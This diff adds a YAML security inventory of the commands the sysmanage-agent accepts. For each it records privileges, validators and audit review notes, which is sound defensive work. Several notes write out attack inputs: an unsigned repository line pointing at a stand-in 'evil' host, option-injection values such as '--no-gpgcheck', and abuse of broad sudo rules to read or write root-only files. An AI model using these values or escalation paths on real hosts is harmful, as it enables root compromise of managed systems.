@@ -1,0 +1,2333 @@
+# Copyright (c) 2024-2026 Bryan Everly
+# Licensed under the GNU Affero General Public License v3.0 (AGPL-3.0).
+# See the LICENSE file in the project root for the full terms.
+#
+# Every way to make an agent act (ROADMAP 28.1): the half the code cannot
+# state reliably, kept by hand.  scripts/command_inventory.py derives the rest
+# (what the agent accepts, the handler each reaches, who sends it, the roles
+# checked) and joins both into docs/security/command-inventory.md.
+# `make lint-command-inventory` fails when an entry is missing for a command
+# or message type the agent accepts, or names one it no longer accepts.
+#
+# One entry per accepted command (section "commands") and inbound message
+# type (section "message_types"), each filled in by reading the handler:
+#   can_do          what it can do on the host, one plain line
+#   runs_as         agent user; root via a sudo rule (which) or via
+#                   sysmanage-agent-helper (which op); root on the root
+#                   builds (Alpine, OpenBSD, macOS); SYSTEM on Windows
+#   validates       the functions that check its input, or "nothing"
+#   deliberate_rce  true for script execution, shell, package install from a
+#                   URL, child-host creation, remote terminal: features that
+#                   run server-chosen code by design
+#   review_notes    concrete concerns (severity high / medium / low; where as
+#                   repo-relative file:Class.function, in sysmanage-agent
+#                   unless the path starts with another repository's name;
+#                   note): the 28.2 worklist.  Nothing here is fixed yet.
+#
+# Section "not_agent_commands": names built with command_type that are not
+# commands to an agent, each with the reason; the page lists them apart.
+#
+# Function names were read from the trees as of 2026-12-17; refactors may
+# rename private helpers.  Update an entry when you change its handler.
+
+commands:
+  add_third_party_repository:
+    can_do: 'Adds a package source the server names: add-apt-repository (PPA or any deb line),
+      dnf copr enable, zypper addrepo, a line in /etc/apk/repositories or a [section] in /etc/pacman.conf,
+      a FreeBSD pkg repos/<name>.conf, a pkgin URL, a Homebrew tap, or a choco/winget source;
+      then refreshes the package catalog.'
+    runs_as: 'Debian/Ubuntu: root via sudo rule add-apt-repository * (shell string); RHEL:
+      sudo dnf copr enable (dnf *); SUSE: sudo zypper addrepo (zypper *); Arch/FreeBSD/NetBSD:
+      root via sysmanage-agent-helper op repo_file_write (signed command) then sudo pkg update
+      / pkgin -y update; Alpine: root agent, install -m 0644; macOS: brew as its owner; Windows:
+      SYSTEM via cmd.exe shell string.'
+    validates:
+    - src/sysmanage_agent/operations/apk_pacman_repository_operations.py:ApkPacmanRepositoryOperations.add
+    - src/sysmanage_agent/operations/bsd_repository_changes.py:freebsd_add
+    - src/sysmanage_agent/operations/bsd_repository_changes.py:netbsd_change
+    - src/sysmanage_agent/operations/bsd_macos_repository_operations.py:BSDMacOSRepositoryOperations.add_homebrew_tap
+    - src/sysmanage_agent/operations/windows_repository_operations.py:WindowsRepositoryOperations.add_windows_repository
+    - installer/common/agent-helper-ops:op_repo_file_write
+    - installer/common/agent-helper-ops:check_content
+    deliberate_rce: true
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/linux_repository_operations.py:LinuxRepositoryOperations.add_apt_repository
+      note: 'FIXED 2026-12-17: operations/repository_input.py:apt_repository_problem
+        (ppa:owner/name or a deb line with an http(s) URL; trusted=, allow-insecure=, allow-weak=,
+        allow-downgrade-to-insecure= refused) and add-apt-repository -y -- REPOSITORY; the sudoers
+        add-apt-repository rule is gone and the root helper op apt_repository repeats the check
+        (operations/apt_repository_root.py). repo_identifier is shlex-quoted but otherwise free
+        text: ''deb [trusted=yes] http://evil/ ./'' adds an unsigned source as root, and a later
+        install_package (sudo apt-get) installs from it. There is no URL or PPA allow-list and no
+        ''--'' (an identifier starting with ''-'' is an add-apt-repository option). The sudo rule
+        ''add-apt-repository *'' gives the agent user the same power directly, bypassing the
+        helper''s signed-content checks (which forbid trusted=yes) used on other OSes.'
+    - severity: low
+      where: src/sysmanage_agent/operations/linux_repository_operations.py:LinuxRepositoryOperations.add_zypper_repository
+      note: 'FIXED 2026-12-17: linux_repository_operations.py:add_zypper_repository checks
+        repository_input.zypper_url_problem (http(s), host, no query/fragment) and repo_id_problem
+        (no leading ''-'') and runs zypper addrepo -f -- URL ALIAS. url and alias are quoted but not
+        checked for a leading ''-'': url=''--no-gpgcheck'' with alias=''http://evil/x.repo'' becomes
+        ''zypper addrepo -f --no-gpgcheck http://evil/x.repo'', a valid unsigned repository added as
+        root. No URL allow-list.'
+    - severity: medium
+      where: src/sysmanage_agent/operations/bsd_repository_changes.py:freebsd_add
+      note: '28.3: an unsigned pkg repository needs a server-supplied pubkey or fingerprints to
+        write signature_type (signature model). FIXED 2026-12-17:
+        bsd_repository_changes.py:freebsd_add refuses file:// URLs and FreeBSD* names (the official
+        repositories), and _NAME/_URL_OK are anchored with \A...\Z (also NetBSD pkgin: no file://).
+        freebsd_config writes no signature_type, so pkg treats the repository as unsigned (default
+        ''none''), and file:// URLs are accepted. The name regex allows ''FreeBSD'', which writes
+        /usr/local/etc/pkg/repos/FreeBSD.conf and overrides the official repository''s url. Also
+        _NAME/_URL_OK use ''$'' with re.match, so a trailing newline passes (url is not stripped
+        here).'
+    - severity: low
+      where: src/sysmanage_agent/operations/apk_pacman_repository_operations.py:pacman_add
+      note: 'FIXED 2026-12-17: apk_pacman_repository_operations.py:_pacman_refusal allows Include
+        = only for /etc/pacman.d/<name> (root-owned mirror lists, e.g. chaotic-mirrorlist); any
+        other local path is refused; regexes anchored \A...\Z. A url starting with ''/'' becomes
+        ''Include = <path>'' in /etc/pacman.conf, pulling a local file into pacman''s root-read
+        config. If that file is agent-writable it can set SigLevel = Never for the section. The
+        helper''s line forms allow ''Include = <signed value>''.'
+    - severity: low
+      where: src/sysmanage_agent/operations/windows_repository_operations.py:WindowsRepositoryOperations.add_windows_repository
+      note: 'FIXED 2026-12-17: windows_repository_operations.py: _SOURCE_NAME anchored \A...\Z
+        with no leading ''-'', and the URL is checked by an allow-list (_SOURCE_URL: http(s) URL,
+        C:\ folder or UNC share; no quote, %, ! or control character). Name and URL are placed
+        inside double quotes in a cmd.exe command line run as SYSTEM. The URL is checked against a
+        deny-list of characters (not an allow-list), and repo_name is not stripped while
+        _SOURCE_NAME uses ''$'' with re.match, so a trailing newline is accepted into the command
+        line.'
+    - severity: low
+      where: src/sysmanage_agent/operations/bsd_macos_repository_operations.py:BSDMacOSRepositoryOperations.add_homebrew_tap
+      note: 'FIXED 2026-12-17: repository_input.py:tap_problem (exactly user/repo, no leading
+        ''-'', no ''..'') in add_homebrew_tap and bsd_repository_changes.homebrew_untap. Which
+        GitHub taps may be trusted at all is a 28.3 policy question. Any ''user/repo'' tap from
+        GitHub is accepted; taps are Ruby formulae that brew later executes as the Homebrew owner.
+        Only a ''/'' presence check, no leading ''-'' check.'
+    - severity: low
+      where: installer/common/agent-helper-ops:_line_forms
+      note: 'FIXED 2026-12-17 (28.2 file-write review): the root helper counted every signed
+        name or URL as a line of its own and allowed ''Include = <any signed value>'', so a signed
+        name such as SigLevel=Never could be written into pacman.conf by the agent account. Now a
+        signed value accounts for a line only when it is one printable word with no space, #, [ ],
+        { }, quote or backslash (repo_token); only a URL, path or @tag is a line on its own;
+        Include only /etc/pacman.d/<name>; check_content splits lines at newlines alone (a carriage
+        return no longer splits one). Agent side: the apk/pacman URL refuses braces, quotes and
+        backslashes, and the FreeBSD URL a backslash (a final one escaped the closing quote of
+        url: "..." in the UCL file, breaking pkg''s whole configuration).'
+  apply_config_profile:
+    can_do: 'Applies a configuration profile: an Ansible playbook run against localhost (ansible-playbook
+      -c local), a DSC v3 document (dsc config set) on Windows, or a server-supplied execution
+      spec (engine binary + arbitrary argv, files, stdin and environment) for Puppet/Salt/Chef/etc.'
+    runs_as: 'sudo-mode hosts: ansible-playbook as root via sysmanage-agent-helper (op playbook;
+      signed envelope or a playbook in a root-owned rules directory); spec engines as the
+      agent user (spec path never uses the helper); root on Alpine/OpenBSD/macOS; SYSTEM on
+      Windows (dsc)'
+    validates:
+    - src/sysmanage_agent/operations/config_mgmt_spec.py:validate (argv non-empty list of
+      strings, known result format)
+    - src/sysmanage_agent/operations/config_mgmt_locator.py:find_engine (argv[0] replaced
+      by a known engine binary)
+    - src/sysmanage_agent/operations/config_mgmt_spec.py:_write_relative (spec files confined
+      to a 0700 workdir)
+    - 'installer/common/agent-helper:op_playbook (signed_playbook / directory_playbook / check_playbook:
+      signed command or root-owned directory, max_bytes, max_timeout)'
+    deliberate_rce: true
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/config_mgmt_spec.py:child_env
+      note: 'FIXED 2026-12-17: operations/config_mgmt_spec.py:validate (_bounds_problem,
+        env_allowed) and child_env. A spec env naming the loader, shell start-up, interpreter search
+        or option variables (LD_*, DYLD_*, PATH, HOME, IFS, BASH_ENV, ENV, PYTHON*, RUBY*, PERL*,
+        GEM_*, NODE_OPTIONS, JAVA_TOOL_OPTIONS, PSModulePath, ComSpec, ANSIBLE_CONFIG,
+        ANSIBLE_*PLUGINS / *PATH) or an invalid name is refused (spec_env_not_allowed), and
+        child_env never layers one. argv after argv[0] stays the spec''s: the engine''s own flags,
+        and the profile is code anyway (next note).'
+    - severity: medium
+      where: src/sysmanage_agent/operations/config_mgmt_operations.py:ConfigMgmtOperations.apply_config_profile
+      note: 'FIXED 2026-12-17: operations/config_mgmt_operations.py:config_management_enabled (from
+        ConfigMgmtOperations.apply_config_profile, before any path runs). A separate host-only switch,
+        config_management.enabled in the agent''s own config file (core/config.py:is_config_management_enabled,
+        on when absent so existing installs keep working); off, every profile (spec, helper, ansible,
+        DSC) is refused (reason config_management_off, fixed message) and the capability report shows
+        apply_config_profile as turned_off_on_host. No server message sets it. Tests:
+        tests/test_config_management_switch.py. Was: A playbook / DSC document / spec is arbitrary code (shell
+        modules, RunCommandOnSet) but is not subject to script_approval or script_execution.enabled;
+        on root agents and Windows it runs as root/SYSTEM with no agent-side signature check beyond
+        the global command_guard.'
+    - severity: low
+      where: src/sysmanage_agent/operations/config_mgmt_operations.py:ConfigMgmtOperations.apply_config_profile
+      note: 'FIXED 2026-12-17: config_mgmt_operations.py:_parameter_problem and
+        config_mgmt_spec.py:timeout_ok/content_ok. Timeouts are numbers from 1 s to 4 h (a
+        non-number is the result timeout_invalid, not an exception); the profile (ansible playbook,
+        DSC resources) and each spec body at most 1 MiB (profile_too_large / spec_too_large); at
+        most 64 spec files.'
+  apply_deployment_plan:
+    can_do: 'Runs a declarative plan: install packages, write files, run argv commands (optionally
+      as root), start/stop/enable/disable services, remove packages; used by OSS plan builders,
+      Pro+ engines and execute_script.'
+    runs_as: commands as the agent user, or 'sudo -n <argv>' when the spec says sudo (bounded
+      by sudoers) on deb/rpm/SUSE/Arch/FreeBSD/NetBSD; steps running systemd-run/find/sed/rsync/curl/chmod/chown/install/mv/useradd/snap/skopeo
+      and rm as root via sysmanage-agent-helper (ops plan_step, plan_removal; signed plan
+      only); files via helper op plan_file; services as service_control; root on Alpine/OpenBSD/macOS;
+      SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/script_approval.py:check_plan (only plans with kind ==
+      'script')
+    - installer/common/agent-helper-plan:op_plan_step (signed plan must hold the exact argv
+      as root, PLAN_TOOLS only, once per occurrence, max_timeout)
+    - installer/common/agent-helper-plan:op_plan_file
+    - src/sysmanage_agent/operations/generic_deployment_plan.py:_parse_pkg_entry / _ok_exit_codes
+    - src/sysmanage_agent/operations/package_name_guard.py:package_name_problem (via install_package
+      / uninstall_packages)
+    deliberate_rce: true
+    review_notes:
+    - severity: high
+      where: src/sysmanage_agent/operations/generic_deployment_plan.py:GenericDeploymentPlanMixin._run_one_plan_command
+      note: '28.3: what a root or SYSTEM agent may run from a plan (no helper, no per-step
+        signature) is the root-agent / signature model, not built in 28.2. Was: On root agents
+        (Alpine/OpenBSD/macOS) and Windows every plan argv runs as root/SYSTEM with no agent-side
+        constraint and no per-step signature check (the helper''s exact-argv signed check exists
+        only in sudo mode). In sudo mode ''sudo'': true prefixes sudo -n to any argv, bounded only
+        by the breadth of the sudoers rules.'
+    - severity: medium
+      where: src/sysmanage_agent/operations/script_approval.py:check_plan
+      note: '28.3: decision, not built: holding unlabeled plans for approval would hold every
+        package, file and service plan; needs a server-side rule for which plans are scripts. Was:
+        Only a plan that labels itself kind == ''script'' is held for approval; the same interpreter
+        commands in an unlabeled plan run on a require_approval host without an approval_id.'
+    - severity: low
+      where: src/sysmanage_agent/operations/generic_deployment_plan.py:GenericDeploymentPlanMixin._apply_plan_service_actions
+      note: 'FIXED 2026-12-17: service_actions go through _handle_service_control, which now
+        checks the list (core/service_manager.py:service_list_ok) and every name per manager
+        (valid_service_name: no ''/'', no leading ''-'' or ''.''), with ''--'' before a systemd unit
+        (build_control_cmd). service_actions go through _handle_service_control, inheriting its
+        unvalidated systemd unit names (systemctl enable /abs/path.service as root).'
+    - severity: low
+      where: src/sysmanage_agent/operations/generic_deployment_plan.py:GenericDeploymentPlanMixin._run_one_plan_command
+      note: 'FIXED 2026-12-17: operations/generic_deployment_plan.py:_plan_bounds_refusal, checked
+        before the first phase: every command timeout a number from 1 s to a day (int() no longer
+        raises mid-plan), at most 1000 entries in each plan list; files are also capped by
+        deploy_files (256 files, 64 MiB). The in-flight journal still records argv and description
+        (logging scope).'
+  apply_updates:
+    can_do: Upgrade a server-supplied list of packages with server-supplied managers (apt,
+      dnf, zypper, pacman, snap, flatpak, fwupd, pkg, syspatch, brew, mas, softwareupdate,
+      winget, choco, Windows Update, restate release), in a background task; the agent's own
+      package is upgraded last.
+    runs_as: agent user; root via sudo rules (apt-get *, dnf *, zypper, pacman, snap refresh
+      *, flatpak update -y *, fwupdmgr update *, pkg); root on Alpine/OpenBSD/macOS; SYSTEM
+      on Windows (Windows Update via powershell -Command)
+    validates:
+    - src/sysmanage_agent/operations/update_operations.py:UpdateOperations._drop_unsafe_names
+    - src/sysmanage_agent/operations/package_name_guard.py:package_name_problem
+    - src/sysmanage_agent/operations/package_name_guard.py:label_problem
+    - src/sysmanage_agent/operations/update_scan_check.py:split
+    - src/sysmanage_agent/operations/update_disk_preflight.py:shortfall
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/update_operations.py:UpdateOperations._drop_unsafe_names
+      note: 'FIXED 2026-12-17: operations/update_scan_check.py:split in
+        UpdateOperations._apply_updates_batch: each (name, manager) must be in this host''s own
+        update scan (remembered from every scan; one fresh scan on a miss; syspatch exempt), so an
+        update request can no longer install a new package (pacman -S --needed, apk add --upgrade,
+        choco upgrade, pkgin install did). URLs and package files are refused by package_name_guard.
+        Names are not checked against the host''s own scan: the server can ''update'' any name the
+        guard accepts, which on dnf/zypper includes an http(s) URL (see install_packages), so this
+        is another install path, not only an upgrade path.'
+    - severity: low
+      where: src/sysmanage_agent/collection/update_detection_windows_apply.py:_collect_windows_update_powershell_cmd
+      note: 'FIXED 2026-12-17:
+        update_detection_windows_apply.py:_collect_windows_update_powershell_cmd never writes the id
+        or title into the script: it reads $env:SYSMANAGE_WU_VALUE, set by windows_update_env in
+        _apply_windows_system_updates. update_id/bundle_id and the title are interpolated into a
+        PowerShell -Command script inside double quotes; safety depends on _command_name feeding the
+        same field to the guard (it does for bundle_id or name, but the guard is the only barrier,
+        and update_id is never copied into the validated entry).'
+    - severity: low
+      where: src/sysmanage_agent/operations/update_operations.py:UpdateOperations._command_name
+      note: 'FIXED 2026-12-17: UpdateOperations._command_name checks bundle_id (else name) for
+        winget and mas, the value their applicators run; _apply_winget_updates uses bundle_id or
+        name the same way (it passed None when bundle_id was null). For winget and mas only ''name''
+        is checked, but the applicators use bundle_id first
+        (update_detection_windows_apply.py:_apply_winget_updates,
+        update_detection_macos_apply.py:_apply_mas_updates), so bundle_id reaches winget/mas
+        unchecked (winget passes it after --id; mas upgrade takes it bare).'
+    - severity: low
+      where: src/sysmanage_agent/operations/update_operations.py:UpdateOperations.apply_updates
+      note: 'FIXED 2026-12-17: apply_updates refuses a malformed or oversized list
+        (package_name_guard.package_list_problem, MAX_UPDATE_NAMES 2000), and
+        _apply_updates_background holds _update_lock so batches run one after another. Unbounded
+        package list; a second call replaces _background_update_task while the first is still
+        running, so overlapping runs are not serialized.'
+  backup_configure:
+    can_do: Validate a server backup policy and install root-owned restate job, key, rules,
+      token, proxy-CA and restate-proxy grant files under /etc/restate; on a storage host
+      also writes restate-proxy's systemd drop-in, proxy.conf, cert and key, and enables/starts/restarts
+      restate-proxy.
+    runs_as: 'agent user; files written as root via sysmanage-agent-helper (op file_put, proxy_unit_user,
+      proxy_key_owner) where the helper is installed, else `sudo -n install`/chown; systemctl
+      daemon-reload/enable/start|restart restate-proxy via sudo (FreeBSD: sudo sysrc + service;
+      Alpine: rc-update/rc-service); root directly on Alpine/OpenBSD/macOS; SYSTEM on Windows
+      (windows_backup.write_file)'
+    validates:
+    - src/sysmanage_agent/backup/job_validation.py:check_policy
+    - src/sysmanage_agent/backup/job_validation.py:check_job
+    - src/sysmanage_agent/backup/job_validation.py:check_target
+    - src/sysmanage_agent/backup/job_validation.py:check_seal
+    - src/sysmanage_agent/backup/job_validation.py:check_hook_option
+    - src/sysmanage_agent/backup/job_validation.py:check_key
+    - src/sysmanage_agent/backup/proxy_access.py:check_host_proxy
+    - src/sysmanage_agent/backup/proxy_access.py:check_storage_proxy
+    - src/sysmanage_agent/backup/proxy_access.py:_check_grant
+    - src/sysmanage_agent/backup/proxy_access.py:grant_repository
+    - src/sysmanage_agent/backup/replicas.py:check_replicas
+    - src/sysmanage_agent/backup/offsite.py:check_offsite
+    - src/sysmanage_agent/backup/restate_contract.py:render_job
+    - installer/common/agent-helper-backup:op_file_put
+    deliberate_rce: false
+    review_notes:
+    - severity: high
+      where: installer/common/agent-helper-backup:op_file_put
+      note: '28.3: backup trust model (check by agent, root acts), not built in 28.2: the helper
+        would need restate''s job validation. Was: The helper checks only that the path is in an
+        agent-managed family (jobs.d, rules.d, tokens, proxy.d, keys, proxy.key ...) and the size (4
+        MiB); the CONTENT is whatever the agent account sends. All policy validation
+        (job_validation) happens in the unprivileged agent, and root then acts on it: restate runs
+        jobs.d files as root and the sudo rule `systemctl --no-block start *` starts any
+        restate-job@ unit. So the agent account (or anything that takes it over) can write a restore
+        job with restore_root=/ and any include, start it, and become root. Check by agent, root
+        acts.'
+    - severity: medium
+      where: src/sysmanage_agent/backup/proxy_access.py:check_host_proxy
+      note: '28.3: backup trust model (storage-host allow-list), not built. Was: The proxy URL
+        (any https host name), CA and pin come from the server with no allow-list of storage hosts;
+        the whole-host capture (append through restate-proxy as root) is sent wherever the server
+        points it, with a token the host mints. Full-host data redirection depends entirely on
+        server trust.'
+    - severity: medium
+      where: src/sysmanage_agent/backup/job_validation.py:storage_mount_point
+      note: '28.3: backup trust model (which datasets are backup areas), not built. Was: A storage
+        policy''s mount_point may be ANY ZFS dataset mount point outside the listed system trees
+        (e.g. a user-data dataset such as /tank/home), not only a backup area; grants, prepare (zfs
+        create, restate init, chown/protect via helper) and seals are then aimed at paths under it.'
+    - severity: low
+      where: src/sysmanage_agent/backup/proxy_mixin.py:BackupProxyMixin._apply_grants
+      note: '28.3: backup trust model, not built (verified 2026-12-17:
+        BackupProxyMixin._apply_grants still writes without a label check). Was: Writes
+        /etc/restate/proxy.d/<client>.conf whenever its text differs, without checking the existing
+        file''s label, so it overwrites a hand-written grant for the same client; only stale-grant
+        REMOVAL checks the label, contrary to the module docstring.'
+    - severity: low
+      where: src/sysmanage_agent/backup/job_validation.py:check_seal
+      note: '28.3: backup trust model; the sudo rule cannot be narrowed by sudoers syntax. Not
+        built. Was: zfs_snapshot seal takes any dataset name matching the regex (e.g. a pool root)
+        and later runs `zfs snapshot -r` on it; the matching sudo rule `zfs snapshot *` is
+        open-ended. Seal keep_days bounded, list sizes bounded (MAX_LIST 64), clients list up to
+        100000.'
+    - severity: low
+      where: src/sysmanage_agent/backup/proxy_access.py:render_grant
+      note: 'FIXED 2026-12-17 (28.2 file-write review): the grant fields (client, token_sha256,
+        target_id, repo_dir, bandwidth) and job_validation''s names (snapshot, account, repo_dir,
+        quiesce_with, dataset, seal path) were anchored with ''$'', which also matches before a final
+        newline; they reach grant and job files and the proxy''s systemd drop-in. All \Z now, and
+        proxy_access.grant_text refuses a control character in any grant line (clone and transfer
+        grants too). The helper''s account and repo_dir checks (agent-helper-backup) likewise.
+        render_job already refused line breaks and restate refuses NUL.'
+  backup_restore:
+    can_do: Restore files from one of this host's snapshots (own repository through restate-proxy,
+      or an off-site copy) into <state>/restore/<run_id>, or with in_place=true over the live
+      filesystem at /, optionally restoring packages, with decryption keys fetched for the
+      run.
+    runs_as: agent user; restate restore runs as root (systemd restate-job@ unit via sudo,
+      or sudo restate run under daemon/detach); job file via helper op file_put; keys installed
+      0600 under /run (helper or sudo); root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/backup/job_validation.py:check_uuid
+    - src/sysmanage_agent/backup/job_builder.py:build_restore_job
+    - src/sysmanage_agent/backup/job_builder.py:_restore_flags
+    - src/sysmanage_agent/backup/job_builder.py:_restore_paths
+    - src/sysmanage_agent/backup/job_builder.py:_in_place_includes
+    - src/sysmanage_agent/backup/job_validation.py:check_snapshot
+    - src/sysmanage_agent/backup/repository_choice.py:read_target
+    - src/sysmanage_agent/backup/key_files.py:check_keys
+    deliberate_rce: true
+    review_notes:
+    - severity: high
+      where: src/sysmanage_agent/backup/job_builder.py:_restore_paths
+      note: '28.3: restore trust model, not built. In part FIXED 2026-12-17:
+        backup/agent_trust.py:restore_excludes (job_builder._restore_paths, transfer.job) now leaves
+        out the agent''s own settings, certificate store, sudoers/doas file, helper rules, state and
+        programs on every in-place restore. Restoring over other system paths in place remains the
+        feature. Was: in_place restores over / any absolute path whose first component is literal
+        (/etc/sudoers.d, /etc/cron.d, /root/.ssh, /usr/bin/x); only the agent state dir is excluded.
+        Not excluded: /etc/sysmanage-agent.yaml, the agent''s sudoers file, the helper''s
+        agent-helper.json rules, so a restore can roll back the agent''s own security configuration.
+        With allow_unverified (server flag) and a repository the server configured (backup_configure
+        proxy URL/CA), this is arbitrary root file write from a server-controlled source.'
+    - severity: medium
+      where: src/sysmanage_agent/backup/job_builder.py:_restore_flags
+      note: '28.3: restore trust model (server flags), not built. Was: packages=true (in place)
+        has restate reinstall the snapshot''s package repositories, keys and packages as root;
+        allow_unverified is a plain server boolean that disables the signer-key check.'
+    - severity: medium
+      where: src/sysmanage_agent/operations/backup_operations.py:BackupOperations.backup_restore
+      note: '28.3: restore trust model (agent-owned staging written by root restate), not built.
+        Was: The staging root <state>/restore/<run_id> is created with os.makedirs by the agent
+        account (agent-owned 0700) and then written into by root restate: the agent account can
+        plant symlinks/directories inside it during the restore (TOCTOU; depends on restate refusing
+        to follow links when restoring to a non-/ root).'
+  backup_run:
+    can_do: 'Start one action of a configured policy (capture, snapshots, estimate, prune,
+      check, copy, du, repack, protect, signatures, seal, prepare, sign, clone, browse list/status/verify/diff)
+      or an unconfigured one: transfer (restore another host''s whole snapshot into / of THIS
+      host), transfer_grant, drill_probe (service/port/file-hash probes), replica copy, retire
+      (delete a former repository), list_repositories/destroy_repository of gone hosts.'
+    runs_as: agent user; restate runs as root via `sudo -n systemctl --no-block start restate-job@<uuid>.<action>.service`
+      (Linux systemd), `daemon -f ... sudo -n restate run <jobfile>` (FreeBSD) or detach.py
+      + sudo (non-systemd Linux, BSDs); job files via helper op file_put; seal `sudo zfs snapshot
+      -r` / `btrfs subvolume snapshot -r`; prepare `sudo zfs create`, `sudo restate init`,
+      helper storage_init_owner/storage_protect (signed prepare); retire/destroy via helper
+      (signed); drill file probe `sudo sha256sum`; root directly on Alpine/OpenBSD/macOS;
+      SYSTEM on Windows (restate.exe spawned)
+    validates:
+    - src/sysmanage_agent/backup/job_validation.py:check_uuid
+    - src/sysmanage_agent/operations/backup_operations.py:_allowed_actions
+    - src/sysmanage_agent/backup/job_builder.py:build_list_job
+    - src/sysmanage_agent/backup/job_builder.py:_browse_path
+    - src/sysmanage_agent/backup/repository_choice.py:read_target
+    - src/sysmanage_agent/backup/transfer.py:check_request
+    - src/sysmanage_agent/backup/transfer.py:check_grant
+    - src/sysmanage_agent/backup/clone.py:check_request
+    - src/sysmanage_agent/backup/drill_probe.py:check
+    - src/sysmanage_agent/backup/storage_retire.py:check
+    - src/sysmanage_agent/backup/gone_repos.py:check_destroy
+    - src/sysmanage_agent/backup/gone_repos.py:check_list
+    - installer/common/agent-helper-backup:signed_prepare
+    deliberate_rce: true
+    review_notes:
+    - severity: high
+      where: src/sysmanage_agent/backup/transfer.py:job
+      note: '28.3: transfer trust model, not built (the agent trust files are now excluded:
+        backup/agent_trust.py, transfer.job). Was: action=transfer needs no local policy: it
+        restores a WHOLE snapshot into restore_root=/ as root, from a proxy URL, token, CA/pin the
+        server sends, with server flags packages=true (installs the snapshot''s repositories, keys
+        and packages) and allow_unverified=true (skip signature check). Only the agent state dir and
+        (by default) network config are excluded. Functionally the server can overwrite any file on
+        the host from a source it controls: arbitrary code as root by design.'
+    - severity: medium
+      where: src/sysmanage_agent/backup/drill_probe.py:_file
+      note: '28.3: drill trust model, not built (verified 2026-12-17: drill_probe._file
+        unchanged). Was: drill_probe runs on ANY host (no policy, not only sandbox copies). The file
+        probe hashes any absolute path (no normalization, no confinement) via `sudo sha256sum --`
+        (sudo rule is bare /usr/bin/sha256sum), giving a hash oracle for root-only files
+        (/etc/shadow, keys). On root agents it reads directly with no size bound, so /dev/zero or a
+        FIFO hangs the task. Up to 20 probes.'
+    - severity: medium
+      where: src/sysmanage_agent/operations/backup_operations.py:seal_argv
+      note: '28.3: sudoers syntax cannot narrow these rules; needs helper ops. Not built. Was:
+        Seal and prepare use broad sudo rules (`zfs snapshot *`, `zfs create *`, `btrfs subvolume
+        snapshot -r *`, `restate init *`); the agent builds the argv from validated fields, but the
+        rules themselves let the agent account pass any options (e.g. `zfs create -o
+        mountpoint=/...`), so validation is agent-side only.'
+    - severity: low
+      where: src/sysmanage_agent/backup/clone.py:_SERVER_URL
+      note: '28.3: clone trust model (http:// enrollment), not built. Was: The clone''s first-boot
+        server URL accepts http://, so a seed (with enrollment token / re-enroll code written into
+        first-boot.sh) can enroll the copy over cleartext; verify_ssl is also server-controlled.'
+    - severity: low
+      where: src/sysmanage_agent/backup/clone.py:first_boot
+      note: 'FIXED 2026-12-17 (28.2 file-write review): clone name, MAC, enrollment tokens and
+        server URL were anchored with ''$'' (a final newline passed) and land in clones.csv and the
+        root-run first-boot.sh heredoc; now \Z, and the first-boot YAML values are quoted with
+        json.dumps (escapes, never a raw line break). transfer.py''s token, hash and name and the
+        drill-firewall / drill-firewall-pf drill id (nft rules, dnsmasq conf) likewise \Z.'
+  change_hostname:
+    can_do: Sets the host's runtime and persistent hostname (hostnamectl, /etc/hostname, rc.conf
+      hostname, /etc/myname, scutil, Rename-Computer).
+    runs_as: 'Linux: root via sudo rules ''hostnamectl set-hostname *'', fallback ''tee /etc/hostname''
+      + ''hostname *''; FreeBSD: sudo ''hostname *'' + ''sysrc *''; OpenBSD root / NetBSD
+      hostname + tee /etc/myname; macOS root scutil; Windows SYSTEM ''powershell -Command
+      Rename-Computer''.'
+    validates:
+    - src/sysmanage_agent/operations/hostname_operations.py:HostnameOperations._validate_hostname
+    deliberate_rce: false
+    review_notes:
+    - severity: medium
+      where: installer/freebsd/sysmanage-agent.sudoers:sysrc *
+      note: '28.3: sudoers wildcards also match spaces and options, so ''sysrc *'' and ''hostname
+        *'' cannot be pinned to one operand; needs a helper op or a fixed-form rule. The handler
+        side is fine (validated name, argv). The handler validates the name (RFC 1123 regex after
+        strip), but the sudo rules it uses are wide open to the agent user. ''sysrc *'' allows
+        ''sysrc -f <any file> var=value'', a root write of arbitrary files. ''hostname *'' (Linux
+        and FreeBSD) allows ''hostname -F <file>'', which loads a root-only file''s first line as
+        the hostname, readable back by anyone. These should be pinned to the exact forms the handler
+        uses (28.3).'
+    - severity: low
+      where: src/sysmanage_agent/operations/hostname_operations.py:HostnameOperations._change_windows_hostname
+      note: 'FIXED 2026-12-17: hostname_operations.py:_change_windows_hostname runs
+        Rename-Computer -NewName $env:SYSMANAGE_NEW_HOSTNAME (the name travels in the environment,
+        never in the script), and _validate_hostname uses re.fullmatch. The name is interpolated
+        into a PowerShell -Command string (''Rename-Computer -NewName "<name>"''). It is safe today
+        only because the hostname regex blocks quotes, ''$'' and spaces; it should be passed as a
+        parameter rather than interpolated.'
+  check_backup_storage:
+    can_do: Open a TCP connection and a TLS handshake to a server-named host/IP and port (the
+      storage host's restate-proxy) and report reachability, TLS result and the peer's SPKI
+      hash.
+    runs_as: agent process only (unprivileged agent user; root on Alpine/OpenBSD/macOS; SYSTEM
+      on Windows); no elevation
+    validates:
+    - src/sysmanage_agent/backup/storage_reach.py:valid_address
+    - src/sysmanage_agent/backup/storage_reach.py:_proxy
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/backup/storage_reach.py:check
+      note: 'Address may be any IP or host name and port any 1-65535 (5 s timeout): the server
+        can use agents as a TCP/TLS port prober of their internal networks and learn the SPKI
+        hash of any TLS service. No data is sent beyond the handshake.'
+  check_reboot_status:
+    can_do: Report whether a reboot is required (and why), plus whether boot needs a disk
+      passphrase; parameters are dropped.
+    runs_as: agent process user; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  check_updates:
+    can_do: Run the local update scan (package manager queries) and send the list of available
+      updates; parameters are dropped.
+    runs_as: agent process user; package catalog refresh through allow-listed sudo tools where
+      the scan uses them; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  check_virtualization_support:
+    can_do: 'Nothing: stub returns a fixed dict (no supported types, platform.system() name);
+      no I/O, parameters ignored.'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
